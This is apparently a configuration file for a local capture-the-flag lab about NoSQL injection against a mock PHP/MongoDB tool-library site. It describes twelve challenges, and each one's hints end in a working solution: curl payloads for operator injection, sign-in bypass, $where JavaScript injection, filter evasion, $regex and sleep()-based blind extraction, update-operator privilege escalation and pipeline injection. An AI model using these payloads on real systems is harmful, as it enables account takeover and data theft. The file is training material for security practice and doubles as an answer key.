@@ -1,0 +1,216 @@
+{
+ "id": "nosql-injection",
+ "order": 200,
+ "title": "NoSQL injection",
+ "flag_prefix": "nosql",
+ "app": "Sawhorse",
+ "app_kind": "the members' site of a tool library, on MongoDB",
+ "summary": "Twelve rooms of a tool library that asks MongoDB whatever its visitors write: operators in the address, in a form and in JSON, a guard that only reads text, a query glued together as JSON, a reset token read with $regex, update operators, errors that quote data, a pipeline that wanders next door, JavaScript in $where with and without anything to see, and a final that needs a field nobody mentioned.",
+ "stack": [
+  "PHP 8.3",
+  "Apache",
+  "MongoDB 8.0"
+ ],
+ "compose": "nosql-injection",
+ "services": [
+  {
+   "name": "Sawhorse",
+   "url": "http://127.0.0.1:8380"
+  }
+ ],
+ "brief": [
+  "Sawhorse is the members' site of a neighbourhood tool library. It is a PHP site in front of a MongoDB database, and each of its twelve rooms asks the database for something with what the visitor sends.",
+  "A MongoDB query is not a sentence, like SQL: it is a document, and a value in it can be a text or a condition. Every room here lets the visitor decide a little more of that document than its author meant."
+ ],
+ "rules": [
+  "In scope: everything on 127.0.0.1:8380. /about says which rooms read forms and which read JSON.",
+  "Flags look like FLAG{nosql_xxxxxxxx} and are dealt again for every new container.",
+  "The database is MongoDB 8.0 and it is not published: every flag is read through the site.",
+  "Every room has a database of its own. What you find in one room does not open another.",
+  "Three rooms need a script: the treasurer (about a hundred requests), the newsletter (about a hundred and fifty, slow on purpose) and the committee room (a few hundred).",
+  "Broke something? `docker compose restart nosql-injection` puts every record back and removes the members who joined. Flags and progress are kept."
+ ],
+ "reference": "reference/index.html",
+ "challenges": [
+  {
+   "id": "shelf",
+   "tier": "easy",
+   "points": 100,
+   "title": "The back room",
+   "where": "/catalogue",
+   "objective": "The catalogue shows one shelf at a time. One item sits on a shelf that no button leads to: a cash tin with a label under its lid. Make the catalogue show every shelf at once.",
+   "hints": [
+    "The shelf is chosen in the address: ?category=garden. The site is PHP, and PHP reads ?category[key]=value as a structure with a key and a value, not as a text.",
+    "A MongoDB condition is a structure whose key starts with a dollar sign: {\"$ne\": \"x\"} means anything but x. No shelf is called x.",
+    "curl -s -g 'http://127.0.0.1:8380/catalogue?category[$ne]=x' | grep -o 'FLAG{[^}]*}'"
+   ],
+   "technique": "Operator injection in the query string ($ne)",
+   "ref": "#operators"
+  },
+  {
+   "id": "desk",
+   "tier": "easy",
+   "points": 100,
+   "title": "The front desk",
+   "where": "/desk",
+   "objective": "Odile is on the desk this week, and her username is on the sign-in page. Sign in as her without her password and read the handover note.",
+   "hints": [
+    "The form posts username and password. A field can also be posted as password[key]=value, and then it reaches the database as a condition instead of a text.",
+    "The query becomes {username: \"odile\", password: {$ne: \"x\"}}: Odile, with any password that is not x.",
+    "curl -s -L -c /dev/null http://127.0.0.1:8380/desk -d 'username=odile' -d 'password[$ne]=x' | grep -o 'FLAG{[^}]*}'"
+   ],
+   "technique": "Sign-in bypass with $ne in a form field",
+   "ref": "#sign-in"
+  },
+  {
+   "id": "ledger",
+   "tier": "easy",
+   "points": 100,
+   "title": "Who has it?",
+   "where": "/ledger",
+   "objective": "The ledger tells you who has a tool if you know its code. One loan was signed out by the committee under a code that is on no shelf tag. List every loan.",
+   "hints": [
+    "Type a single quote as the code. The page fails, because your text lands inside a line of JavaScript that the database runs on every loan: this.tool == '...'",
+    "Close the quote and add a condition that is true for every loan. Leave a quote open at the end for the one that was already there.",
+    "curl -s -G http://127.0.0.1:8380/ledger --data-urlencode \"tool=x' || '1'=='1\" | grep -o 'FLAG{[^}]*}'"
+   ],
+   "technique": "JavaScript injection in $where (a condition that is always true)",
+   "ref": "#javascript"
+  },
+  {
+   "id": "keys",
+   "tier": "medium",
+   "points": 200,
+   "title": "The keyholder's hook",
+   "where": "/keys",
+   "objective": "The key cabinet opens a member's hook for their name and PIN. Nobody tells you who the keyholder is. Open hooks without a PIN until you find the one with the keys to the building.",
+   "hints": [
+    "This endpoint only reads JSON, and JSON can carry an object where the page sends a text: \"pin\": {\"$ne\": null}. Do the same with the member name and see whose hook opens.",
+    "It is the same member every time: the first one that matches. Leave out the ones you have already seen with $nin and the next one answers.",
+    "curl -s http://127.0.0.1:8380/api/keys/open -H 'Content-Type: application/json' -d '{\"member\": {\"$nin\": [\"probationer\"]}, \"pin\": {\"$ne\": null}}'   Add each name that comes back to the list and send it again."
+   ],
+   "technique": "Operators in a JSON body; walking the accounts with $nin",
+   "ref": "#which-account"
+  },
+  {
+   "id": "workshop",
+   "tier": "medium",
+   "points": 200,
+   "title": "No dollar signs",
+   "where": "/workshop",
+   "objective": "The workshop door works like the key cabinet, but it throws out any request that contains a dollar sign. Hollis is the door steward this month. Open the door as Hollis without the code.",
+   "hints": [
+    "The guard looks at the request as text, before anything reads it as JSON. The database gets the request after it has been read as JSON.",
+    "JSON has a second way of writing any character: \\u and its number. A dollar sign is \\u0024, and that is not what the guard looks for.",
+    "curl -s -c /tmp/sawhorse.txt http://127.0.0.1:8380/api/workshop/unlock -H 'Content-Type: application/json' -d '{\"member\": \"hollis\", \"code\": {\"\\u0024ne\": null}}'; curl -s -b /tmp/sawhorse.txt http://127.0.0.1:8380/workshop | grep -o 'FLAG{[^}]*}'"
+   ],
+   "technique": "Filter bypass: the operator written as \\u0024",
+   "ref": "#filters"
+  },
+  {
+   "id": "kiosk",
+   "tier": "medium",
+   "points": 200,
+   "title": "Locker 1",
+   "where": "/kiosk",
+   "objective": "The returns kiosk only accepts text, so brackets do nothing here. Locker 1 belongs to the caretaker, card SH-0007. Find out what is inside it.",
+   "hints": [
+    "Type a double quote as the PIN and read the complaint: the kiosk could not read its own query. It writes the query as JSON text and pastes your two values into it.",
+    "The text is {\"card\":\"...\",\"pin\":\"...\"}. Close the PIN's string and write \"pin\" again, this time with a condition: when a key appears twice in JSON, the last one wins.",
+    "One quote is left over at the end, and $comment takes any text: curl -s http://127.0.0.1:8380/kiosk -d 'card=SH-0007' --data-urlencode 'pin=\",\"pin\":{\"$ne\":\"\"},\"$comment\":\"' | grep -o 'FLAG{[^}]*}'"
+   ],
+   "technique": "Injection into a query written as JSON text (repeated key, $comment)",
+   "ref": "#json-text"
+  },
+  {
+   "id": "treasurer",
+   "tier": "medium",
+   "points": 200,
+   "title": "A link nobody emailed you",
+   "where": "/treasurer",
+   "objective": "The treasurer's sign-in compares the passphrase properly. \"Forgot the passphrase\" emails Wren a link with a token of twenty characters. You cannot read her email: read the token out of the database and choose her passphrase yourself.",
+   "hints": [
+    "Ask for a link for wren first. Then look at the page that link would open, /treasurer/reset?token=...: it says whether a token is valid, and it takes the token as it comes.",
+    "token[$regex]=^a asks whether there is a valid token that starts with a, and the page answers 200 or 404. Sixteen possible characters, twenty positions.",
+    "T=''; for i in $(seq 20); do for c in 0 1 2 3 4 5 6 7 8 9 a b c d e f; do [ \"$(curl -s -o /dev/null -w '%{http_code}' -g \"http://127.0.0.1:8380/treasurer/reset?token[\\$regex]=^$T$c\")\" = 200 ] && T=\"$T$c\" && break; done; done; echo \"$T\"   Then open /treasurer/reset?token= with the whole token and choose a passphrase."
+   ],
+   "technique": "Blind extraction with $regex through a page that only says yes or no",
+   "ref": "#blind"
+  },
+  {
+   "id": "card",
+   "tier": "hard",
+   "points": 300,
+   "title": "Promote yourself",
+   "where": "/card",
+   "objective": "Join the library and look at your card: your role is member. Committee members see the committee notice board on the same page. The patch endpoint refuses to $set your role. Become committee anyway.",
+   "hints": [
+    "The patch is a MongoDB update document and the endpoint applies it as it is. The check only looks inside $set, and $set is one update operator of many.",
+    "$rename moves a value from one field to another, and you are allowed to write whatever you like in phone. ($min does it in one step: \"committee\" sorts before \"member\".)",
+    "With the sh_card cookie of your browser: curl -s -X PATCH http://127.0.0.1:8380/api/card -b 'sh_card=...' -H 'Content-Type: application/json' -d '{\"$set\": {\"phone\": \"committee\"}}'   and then the same with -d '{\"$rename\": {\"phone\": \"role\"}}'. Reload /card."
+   ],
+   "technique": "Update operator injection ($rename, $min) past a check on $set",
+   "ref": "#updates"
+  },
+  {
+   "id": "stock",
+   "tier": "hard",
+   "points": 300,
+   "title": "The padlock code",
+   "where": "/stock",
+   "objective": "The stock search returns four fields of each item. The records hold more, among other things a padlock code: four digits for every item except the lockable site box. Read the padlock code of the site box.",
+   "hints": [
+    "Send a filter the database cannot run, such as {\"filter\": {\"name\": {\"$bogus\": 1}}}, and read the answer: the endpoint repeats the database's error word for word.",
+    "An error can quote data. $where runs JavaScript on each record, and JavaScript can fail on purpose with the whole record in the message: throw new Error(JSON.stringify(this))",
+    "Without JavaScript: turning a text that is not a number into a number fails, and the error quotes the text. curl -s http://127.0.0.1:8380/api/stock/search -H 'Content-Type: application/json' -d '{\"filter\": {\"$expr\": {\"$toInt\": \"$padlock\"}}}'"
+   ],
+   "technique": "Error-based extraction (throw in $where, $toInt in $expr)",
+   "ref": "#errors"
+  },
+  {
+   "id": "reports",
+   "tier": "hard",
+   "points": 300,
+   "title": "Next door",
+   "where": "/reports",
+   "objective": "A report is a pipeline over the loans collection, and the page mentions three other collections in the same database. One of them is called safe. Read what is in it.",
+   "hints": [
+    "$match, $group and $sort never leave loans. Some stages take the name of another collection.",
+    "$lookup joins another collection to each document, and $unionWith simply appends another collection's documents to the results. The stages that write ($out, $merge) are refused; these two only read.",
+    "curl -s http://127.0.0.1:8380/api/reports/run -H 'Content-Type: application/json' -d '{\"pipeline\": [{\"$unionWith\": \"safe\"}]}' | grep -o 'FLAG{[^}]*}'"
+   ],
+   "technique": "Aggregation pipeline injection ($unionWith, $lookup)",
+   "ref": "#pipelines"
+  },
+  {
+   "id": "newsletter",
+   "tier": "hard",
+   "points": 300,
+   "title": "Nothing to see",
+   "where": "/newsletter",
+   "objective": "The newsletter page says the same thing whatever you type. Behind it, your member number goes into a line of JavaScript, as in the ledger. The members' book keeps a door_code for each member: read the chair's, member M-0001.",
+   "hints": [
+    "The page shows nothing, but it takes time. JavaScript inside MongoDB has sleep(): the number M-0001' && sleep(2000) && '1'=='1 makes the page two seconds slower, and only because M-0001 exists.",
+    "Put a question in front of the sleep: M-0001' && this.door_code[0]=='F' && sleep(2000) && '1'=='1 is slow only when the answer is yes. Keep M-0001 at the front, or the sleep runs once for every member.",
+    "Script it. For each position ask this.door_code.charCodeAt(N) > M and halve the range: seven requests per character. One question by hand: time curl -s -o /dev/null http://127.0.0.1:8380/newsletter --data-urlencode \"number=M-0001' && this.door_code.length > 10 && sleep(1000) && '1'=='1\""
+   ],
+   "technique": "Time-based blind extraction with sleep() in $where",
+   "ref": "#time"
+  },
+  {
+   "id": "committee",
+   "tier": "final",
+   "points": 500,
+   "title": "The committee room",
+   "where": "/committee",
+   "objective": "The minutes are behind two steps: a password, and one of the three spare words each officer was given on paper. The chair's username is rowan. Get through both steps and read the minutes.",
+   "hints": [
+    "Step one falls to {\"$ne\": null}. Step two is compared in PHP, text against text, so no operator helps: you need a real spare word, and the words are kept somewhere in the officer's record.",
+    "The sign-in hands your whole JSON body to the database as the filter, so you can add keys of your own. Add \"$where\": \"false\" and then \"$where\": \"true\": the sign-in now answers any question about the chair's record that you can write in JavaScript.",
+    "Ask for the names of the fields first: Object.keys(this).join(',').charCodeAt(0) > 96, position by position. One field appears nowhere on the site. Read its first value the same way and type it at step two."
+   ],
+   "technique": "$where added to a filter built from the whole body: hidden fields and blind extraction, chained with $ne",
+   "ref": "#whole-body"
+  }
+ ]
+}
